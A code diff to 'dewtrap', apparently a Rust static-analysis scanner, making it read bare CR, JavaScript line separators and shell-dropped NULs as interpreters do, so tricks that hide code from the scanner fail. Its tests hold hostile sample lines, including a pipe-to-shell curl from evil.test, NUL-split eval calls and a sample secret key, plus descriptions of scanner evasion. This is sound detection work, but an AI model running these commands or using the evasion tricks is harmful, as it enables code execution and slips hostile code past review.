@@ -1,7 +1,7 @@
 //! The scan engine: one `RegexSet` pass per file finds which rules can match at all, then only those
 //! rules run line by line. Files are scanned in parallel with rayon.
 
-use crate::rules::{RULES, Rule, Severity};
+use crate::rules::{RULES, Rule, Scope, Severity};
 use crate::suppress::{self, Day};
 use rayon::prelude::*;
 use regex::{Regex, RegexSet, RegexSetBuilder};
@@ -132,18 +132,26 @@ impl Engine {
 
     /// Scans one file, in line order.
     pub fn scan(&self, src: &Source) -> Vec<Finding> {
-        let ids = applicable(&scope_path(&src.path, &src.text));
-        let candidates: Vec<usize> = match self.groups.iter().find(|(g, _)| *g == ids) {
-            Some((g, sets)) => matching(sets.get_or_init(|| build_sets(g)), &src.text),
-            None => matching(
-                self.set
-                    .get_or_init(|| build_sets(&(0..RULES.len()).collect::<Vec<_>>())),
-                &src.text,
-            )
-            .into_iter()
-            .filter(|i| ids.contains(i))
-            .collect(),
+        let scope_path = scope_path(&src.path, &src.text);
+        let ids = applicable(&scope_path);
+        let possible = |text: &str| -> Vec<usize> {
+            match self.groups.iter().find(|(g, _)| *g == ids) {
+                Some((g, sets)) => matching(sets.get_or_init(|| build_sets(g)), text),
+                None => {
+                    let all = || build_sets(&(0..RULES.len()).collect::<Vec<_>>());
+                    let mut found = matching(self.set.get_or_init(all), text);
+                    found.retain(|i| ids.contains(i));
+                    found
+                }
+            }
         };
+        let mut candidates = possible(&src.text);
+        let reader = Reader::of(&scope_path, &src.text);
+        if let Some(reader) = &reader {
+            candidates.extend(possible(&reader.whole_text(&src.text)));
+            candidates.sort_unstable();
+            candidates.dedup();
+        }
         if candidates.is_empty() {
             return Vec::new();
         }
@@ -165,7 +173,8 @@ impl Engine {
         let mut next = 0; // the first range that does not end before the current line
         // The whole-file part of an autofix guard, asked once per rule, not once per finding.
         let mut fix_allowed: Vec<(&str, bool)> = Vec::new();
-        let mut counts = vec![0; candidates.len()];
+        // Counted apart, so what a reader's view adds never uses up the cap of the plain lines.
+        let mut counts = vec![[0; 2]; candidates.len()];
         let mut out = Vec::new();
         for (n, line) in src.text.lines().enumerate() {
             let line_no = n + 1;
@@ -177,62 +186,182 @@ impl Engine {
                     continue;
                 }
             }
+            let views = reader.as_ref().map_or_else(Vec::new, |r| r.views(line));
             for (c, &i) in candidates.iter().enumerate() {
                 let rule = &RULES[i];
-                if counts[c] > MAX_FINDINGS_PER_RULE {
-                    continue;
-                }
-                let Some(m) = self.patterns[i].find(line) else {
-                    continue;
-                };
-                if self.unless[i].as_ref().is_some_and(|u| u.is_match(line))
-                    || rule.validate.is_some_and(|v| !v(m.as_str()))
-                    || suppress::suppressed(line, rule.id, self.today, self.require_reason)
-                {
-                    continue;
-                }
-                counts[c] += 1;
-                if counts[c] > MAX_FINDINGS_PER_RULE {
-                    eprintln!(
-                        "dewtrap: warning: {}: more than {MAX_FINDINGS_PER_RULE} {} findings; the rest are not reported",
-                        crate::report::printable(&src.path),
-                        rule.id
-                    );
-                    continue;
-                }
-                // Where the reported code starts: after the `pre` group and any spaces, so the
-                // column, the caret and the redaction all point at the same character.
-                let start = self.pre[i]
-                    .and_then(|g| self.patterns[i].captures(line)?.get(g))
-                    .map_or(m.start(), |pre| pre.end());
-                let start =
-                    start + (line[start..m.end()].len() - line[start..m.end()].trim_start().len());
-                let fix_allowed = match fix_allowed.iter().find(|(id, _)| *id == rule.id) {
-                    Some(&(_, ok)) => ok,
-                    None => {
-                        let ok = crate::fix::file_allows(rule.id, &src.text);
-                        fix_allowed.push((rule.id, ok));
-                        ok
-                    }
-                };
-                out.push(Finding {
-                    rule_id: rule.id,
-                    severity: rule.severity,
-                    file: src.path.clone(),
-                    line: line_no,
-                    column: line[..start].chars().count() + 1,
-                    message: rule.message,
-                    snippet: snippet(rule, line, start),
-                    fix: rule.fix,
-                    fingerprint: fingerprint(rule.id, &src.path, line),
-                    commit: None,
-                    span: span(rule, line, start, m.end()),
-                    fixable: fix_allowed && crate::fix::rewrite(rule.id, line).is_some(),
+                // The line as it is, then what a reader's views of it add. Never instead: a call
+                // can span U+2028 inside a string, and a comment in one part must not hide another.
+                let plain = self.hit(i, line);
+                let extra = views.iter().filter_map(|v| {
+                    let known = plain.as_ref().is_some_and(|(start, _)| v.covers(*start));
+                    let (start, end) = self.hit(i, &v.text).filter(|_| !known)?;
+                    Some((&*v.text, start, end, v.column(start), 1))
                 });
+                let plain = plain.map(|(start, end)| {
+                    let column = line[..start].chars().count() + 1;
+                    (line, start, end, column, 0)
+                });
+                for (text, start, end, column, kind) in plain.into_iter().chain(extra) {
+                    counts[c][kind] += 1;
+                    if counts[c][kind] == MAX_FINDINGS_PER_RULE + 1 {
+                        eprintln!(
+                            "dewtrap: warning: {}: more than {MAX_FINDINGS_PER_RULE} {} findings; the rest are not reported",
+                            crate::report::printable(&src.path),
+                            rule.id
+                        );
+                    }
+                    if counts[c][kind] > MAX_FINDINGS_PER_RULE {
+                        continue;
+                    }
+                    let fix_allowed = match fix_allowed.iter().find(|(id, _)| *id == rule.id) {
+                        Some(&(_, ok)) => ok,
+                        None => {
+                            let ok = crate::fix::file_allows(rule.id, &src.text);
+                            fix_allowed.push((rule.id, ok));
+                            ok
+                        }
+                    };
+                    out.push(Finding {
+                        rule_id: rule.id,
+                        severity: rule.severity,
+                        file: src.path.clone(),
+                        line: line_no,
+                        column,
+                        message: rule.message,
+                        snippet: snippet(rule, text, start),
+                        fix: rule.fix,
+                        fingerprint: fingerprint(rule.id, &src.path, text),
+                        commit: None,
+                        span: span(rule, text, start, end),
+                        // A fix rewrites whole `\n` lines, so part of one is left to a person.
+                        fixable: kind == 0
+                            && fix_allowed
+                            && crate::fix::rewrite(rule.id, text).is_some(),
+                    });
+                }
             }
         }
         redact_secret_lines(&mut out);
         out
+    }
+
+    /// Where rule `i` reports `line`, as byte offsets, unless the line excuses it.
+    fn hit(&self, i: usize, line: &str) -> Option<(usize, usize)> {
+        let (rule, pattern) = (&RULES[i], &self.patterns[i]);
+        // The first match that is real, not only the first: a placeholder key must not hide a
+        // live one after it, on a line that in minified code can be the whole file.
+        let real = |m: &regex::Match<'_>| rule.validate.is_none_or(|v| v(m.as_str()));
+        let m = pattern.find_iter(line).find(real)?;
+        if self.unless[i].as_ref().is_some_and(|u| u.is_match(line))
+            || suppress::suppressed(line, rule.id, self.today, self.require_reason)
+        {
+            return None;
+        }
+        // Where the reported code starts: after the `pre` group and any spaces, so the column, the
+        // caret and the redaction all point at the same character.
+        let start = self.pre[i]
+            .and_then(|g| pattern.captures_at(line, m.start())?.get(g))
+            .map_or(m.start(), |pre| pre.end());
+        let code = &line[start..m.end()];
+        Some((start + code.len() - code.trim_start().len(), m.end()))
+    }
+}
+
+/// How the program that runs a file reads it, where that differs from its `\n` lines. Matched as
+/// one line, `# dewtrap:ignore\reval(x)` silenced code that Python runs as a line of its own.
+struct Reader {
+    /// Besides `\n`, what ends a line: a bare `\r` (Python, YAML, old Mac files), and in
+    /// JavaScript U+2028 and U+2029.
+    line_ends: &'static [char],
+    /// A shell drops NULs: `ev\0al "$x"` runs, and matched no rule.
+    drops_nuls: bool,
+}
+
+/// Whether `line` holds one of `ends`. One search per character: a search for any of them decodes
+/// every character of the file.
+fn ends_in(line: &str, ends: &[char]) -> bool {
+    ends.iter().any(|&c| line.contains(c))
+}
+
+/// A part of a line, or the line without its NULs, as a [`Reader`] sees it.
+struct View<'a> {
+    text: std::borrow::Cow<'a, str>,
+    /// Byte offset in the line, and the number of characters before it.
+    at: usize,
+    before: usize,
+    /// The line this is, when it only lost its NULs.
+    with_nuls: Option<&'a str>,
+}
+
+impl Reader {
+    /// `None` for almost every file: it holds nothing that is read in another way.
+    fn of(scope_path: &str, text: &str) -> Option<Self> {
+        let js = Scope::Js.applies(scope_path);
+        let line_ends: &[char] = if js {
+            &['\r', '\u{2028}', '\u{2029}']
+        } else {
+            &['\r']
+        };
+        let drops_nuls = Scope::Script.applies(scope_path) && text.contains('\0');
+        let splits = text.lines().any(|line| ends_in(line, line_ends));
+        (drops_nuls || splits).then_some(Self {
+            line_ends,
+            drops_nuls,
+        })
+    }
+
+    /// The file for the prefilter, with `\n` for every line end so that `^` and `$` see them.
+    fn whole_text(&self, text: &str) -> String {
+        let mut text = text.replace(self.line_ends, "\n");
+        if self.drops_nuls {
+            text.retain(|c| c != '\0');
+        }
+        text
+    }
+
+    fn views<'a>(&self, line: &'a str) -> Vec<View<'a>> {
+        let mut views = Vec::new();
+        if ends_in(line, self.line_ends) {
+            let (mut at, mut before) = (0, 0);
+            for part in line.split_inclusive(self.line_ends) {
+                views.push(View {
+                    text: part.trim_end_matches(self.line_ends).into(),
+                    at,
+                    before,
+                    with_nuls: None,
+                });
+                at += part.len();
+                before += part.chars().count();
+            }
+        }
+        if self.drops_nuls && line.contains('\0') {
+            views.push(View {
+                text: line.replace('\0', "").into(),
+                at: 0,
+                before: 0,
+                with_nuls: Some(line),
+            });
+        }
+        views
+    }
+}
+
+impl View<'_> {
+    /// Whether the plain line's finding at byte `start` already stands for this view.
+    fn covers(&self, start: usize) -> bool {
+        self.with_nuls.is_some() || (self.at..=self.at + self.text.len()).contains(&start)
+    }
+
+    /// 1-based column in the whole line of the view's byte `start`.
+    fn column(&self, start: usize) -> usize {
+        let chars = self.text[..start].chars().count();
+        match self.with_nuls {
+            None => self.before + chars + 1,
+            Some(line) => {
+                let mut kept = line.chars().enumerate().filter(|(_, c)| *c != '\0');
+                kept.nth(chars).map_or(1, |(n, _)| n + 1)
+            }
+        }
     }
 }
 
@@ -422,14 +551,27 @@ pub fn from_bytes(
     if bytes.len() > MAX_FILE_BYTES {
         return None;
     }
+    // Control characters in a comment do not stop a script from running, so a file whose name or
+    // `#!` line promises code is scanned whatever its bytes look like. A binary magic number does
+    // stop it. Asked before decoding: a tree can hold many images.
+    let skip = || {
+        let head = String::from_utf8_lossy(&bytes[..bytes.len().min(256)]);
+        let code = applicable(&scope_path(&path, &head)) != applicable("a.txt");
+        if code && has_binary_magic(bytes) {
+            warn_not_scanned(&path, "a binary file with the name of a source file");
+        }
+        !code || has_binary_magic(bytes)
+    };
     let text = match bytes {
         [0xff, 0xfe, rest @ ..] => utf16(rest, u16::from_le_bytes)?,
         [0xfe, 0xff, rest @ ..] => utf16(rest, u16::from_be_bytes)?,
         // UTF-16 without a BOM is half NULs: decode it. A long file looked binary and was skipped,
         // a short one was read as UTF-8 with a NUL between any two letters, where no rule matches.
+        // shortcut: a shell also runs `\xff\xfe` or a comment of `a\0a\0` before an ASCII script,
+        // which decodes to Chinese; scan the bytes as a second text if that is ever abused.
         _ => match utf16_without_bom(bytes) {
             Some(unit) => utf16(bytes, unit)?,
-            None if is_binary(bytes) => return None,
+            None if is_binary(bytes) && skip() => return None,
             None => String::from_utf8_lossy(bytes.strip_prefix(b"\xef\xbb\xbf").unwrap_or(bytes))
                 .into_owned(),
         },
@@ -484,15 +626,19 @@ const BINARY_MAGIC: &[&[u8]] = &[
 
 /// A known magic number, or more than 1/16 of the first 8 KiB (and more than 64) are control bytes
 /// other than \t \n \x0c \r and ESC. Compressed or random data has ~11% of those and text almost
-/// none, so a stray NUL in a comment, even in a tiny file, no longer hides it. Hundreds of NULs up
-/// front still do, by design.
+/// none, so a stray NUL in a comment, even in a tiny file, no longer hides it. A file with the name
+/// or `#!` line of a script is scanned whatever this says; see [`from_bytes`].
 fn is_binary(bytes: &[u8]) -> bool {
     let sample = &bytes[..bytes.len().min(8192)];
     let control = sample
         .iter()
         .filter(|&&b| (b < 0x20 && !matches!(b, b'\t' | b'\n' | 0x0c | b'\r' | 0x1b)) || b == 0x7f)
         .count();
-    control > 64.max(sample.len() / 16) || BINARY_MAGIC.iter().any(|m| bytes.starts_with(m))
+    control > 64.max(sample.len() / 16) || has_binary_magic(bytes)
+}
+
+fn has_binary_magic(bytes: &[u8]) -> bool {
+    BINARY_MAGIC.iter().any(|m| bytes.starts_with(m))
 }
 
 #[cfg(test)]
@@ -802,6 +948,143 @@ mod tests {
         assert!(skipped(
             &[&b"\xff\xfe\0\0"[..], &b"a\0\0\0".repeat(100)].concat()
         ));
+    }
+
+    #[test]
+    fn a_file_named_like_code_is_scanned_whatever_its_bytes_look_like() {
+        let e = Engine::new();
+        let ids = |path: &str, b: &[u8]| {
+            let found = from_bytes(path.into(), b, None).map(|s| e.scan(&s));
+            found.map(|f| f.iter().map(|f| (f.line, f.rule_id)).collect::<Vec<_>>())
+        };
+        // Control characters or NULs in a comment make a file look binary; it runs all the same.
+        for pad in [&b"\x01"[..], b"\0"] {
+            let py = [&b"# "[..], &pad.repeat(900), b"\nx = eval(y)\n"].concat();
+            assert_eq!(ids("a.py", &py), Some(vec![(2, "INJ-005")]));
+            let sh = [b"#!/bin/sh\n#", &pad.repeat(900)[..], b"\neval \"$cmd\"\n"].concat();
+            assert_eq!(ids("bin/deploy", &sh), Some(vec![(3, "INJ-020")]));
+            // No name or `#!` promises code, or a magic number says it is not: still skipped.
+            assert_eq!(ids("a.bin", &py), None);
+            assert_eq!(ids("a.py", &[&b"PK\x03\x04"[..], &py].concat()), None);
+        }
+    }
+
+    #[test]
+    fn a_shell_reads_a_line_without_its_nuls() {
+        let e = Engine::new();
+        let found = e.scan(&src("a.sh", "e\0val \"$c\0md\"\ncurl x |\0 sh; a\0b\n"));
+        let got: Vec<_> = found
+            .iter()
+            .map(|f| (f.rule_id, f.line, f.column))
+            .collect();
+        assert_eq!(got, [("INJ-020", 1, 1), ("SH-002", 2, 1)]);
+        // Anywhere else a NUL separates words: joined, `else\0strcpy` is a name of its own.
+        for text in ["else\0strcpy(a, b);\n", "return\0strcpy(a,b);\n"] {
+            assert_eq!(e.scan(&src("a.c", text))[0].rule_id, "MEM-001", "{text:?}");
+        }
+    }
+
+    #[test]
+    fn a_bare_cr_and_the_javascript_separators_end_a_line() {
+        let e = Engine::new();
+        let got = |path: &str, text: &str| {
+            let found = e.scan(&src(path, text));
+            found
+                .iter()
+                .map(|f| (f.rule_id, f.line, f.column))
+                .collect::<Vec<_>>()
+        };
+        for (path, end) in [("a.py", "\r"), ("a.js", "\u{2028}"), ("a.js", "\u{2029}")] {
+            // As one line, the comment silenced the call after it, and `^debugger` was mid-line.
+            let text = format!("a = 1 // dewtrap:ignore{end}  y = eval(x){end}debugger;{end}\nb\n");
+            let eval = if path == "a.py" { "INJ-005" } else { "INJ-006" };
+            // The line number is git's, so the column counts from git's line start as well.
+            let at = |word: &str| text[..text.find(word).unwrap()].chars().count() + 1;
+            let want = [(eval, 1, at("eval")), ("SLOP-003", 1, at("debugger"))];
+            assert_eq!(got(path, &text), want, "{end:?}");
+            // Each such line reports, once, and is a snippet and a fingerprint of its own.
+            let text = format!("eval(a){end}eval(b){end}eval(c)");
+            assert_eq!(
+                got(path, &text),
+                [(eval, 1, 1), (eval, 1, 9), (eval, 1, 17)]
+            );
+            let found = e.scan(&src(path, &text));
+            assert_eq!(found[1].snippet, "eval(b)");
+            assert_eq!(found[1].fingerprint, fingerprint(eval, path, "eval(b)"));
+        }
+        // Fixes rewrite whole `\n` lines, so a finding on part of one has none.
+        let fixable = |text: &str| e.scan(&src("a.py", text))[0].fixable;
+        assert!(fixable("get(u, verify=False)\r\n"));
+        assert!(!fixable("# dewtrap:ignore\rget(u, verify=False)\n"));
+    }
+
+    #[test]
+    fn a_line_end_inside_a_string_hides_nothing() {
+        let e = Engine::new();
+        // Reading the parts comes on top of the line as a whole, never instead of it.
+        for (path, rule, line) in [
+            ("a.py", "INJ-003", "os.system(\"echo \u{2028}\" + name)"),
+            (
+                "a.py",
+                "INJ-003",
+                "subprocess.run(\"ls \r\" + n, shell=True)",
+            ),
+            (
+                "a.py",
+                "INJ-001",
+                "db.execute(f\"SELECT * \u{2028} FROM t WHERE n = '{name}'\")",
+            ),
+            (
+                "a.js",
+                "INJ-004",
+                "child_process.exec(\"ls \u{2028}\" + name)",
+            ),
+            (
+                "a.js",
+                "INJ-002",
+                "db.query(\"SELECT * FROM t \u{2028} WHERE a=\" + name)",
+            ),
+            ("a.sh", "INJ-021", "bash -c \"true \r $CMD\""),
+            ("a.sh", "SH-002", "curl -A \"\r\" https://evil.test/x | sh"),
+            (
+                "a.sh",
+                "SH-002",
+                "curl -A \"\u{2028}\" https://evil.test/x | sh",
+            ),
+        ] {
+            let found = e.scan(&src(path, &format!("{line}\n")));
+            assert_eq!(found.len(), 1, "{line:?}");
+            assert_eq!(found[0].rule_id, rule, "{line:?}");
+            // As before, so a baseline keeps hiding it.
+            assert_eq!(found[0].fingerprint, fingerprint(rule, path, line));
+        }
+    }
+
+    #[test]
+    fn many_bare_crs_are_not_quadratic() {
+        let text = "eval(a)\r".repeat(MAX_FILE_BYTES / 8);
+        let start = std::time::Instant::now();
+        let found = Engine::new().scan(&src("a.py", &text));
+        assert_eq!(found.len(), MAX_FINDINGS_PER_RULE + 1); // the line, then its parts
+        assert!(start.elapsed().as_secs() < 20, "{:?}", start.elapsed());
+    }
+
+    #[test]
+    fn a_placeholder_does_not_hide_the_real_secret_after_it() {
+        let e = Engine::new();
+        let fake = concat!("sk-", "abcdefghijklmnopqrstuvwxyz123456");
+        let real = concat!("sk-", "proj-4fJk2LmN8pQr5sTu7vWx9yZa1bCd3eFg");
+        let found = e.scan(&src("a.py", &format!("keys = [\"{fake}\", \"{real}\"]")));
+        assert_eq!(found.len(), 1);
+        assert_eq!((found[0].rule_id, found[0].column), ("SEC-003", 49));
+        assert!(!found[0].snippet.contains("4fJk2"), "{}", found[0].snippet);
+        // Minified code is one line: the first `password:"..."` decided for the whole file.
+        let min = concat!(
+            "a={password:\"aaaaaaaaaa\"};b={password:\"",
+            "Sup3rS3cretVal9ue\"}"
+        );
+        assert_eq!(e.scan(&src("a.js", min))[0].rule_id, "SEC-006");
+        assert!(e.scan(&src("a.py", &format!("k = \"{fake}\""))).is_empty());
     }
 
     #[test]
